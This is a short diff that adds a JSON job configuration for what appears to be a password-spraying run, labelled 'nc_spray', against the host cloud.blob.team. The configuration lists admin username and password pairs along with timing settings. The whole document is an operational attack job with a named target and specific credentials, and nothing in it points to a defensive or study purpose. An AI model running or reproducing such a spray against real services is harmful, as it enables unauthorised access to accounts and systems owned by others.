@@ -1,0 +1,1 @@
+{"jobs": [{"seq": "np16", "type": "nc_spray", "base": "https://cloud.blob.team", "pairs": [["admin", "J3lim@n3k94"], ["admin", "fatalerr23"]], "timeout": 45, "sleep_ms": 300}], "batch": "np16"}
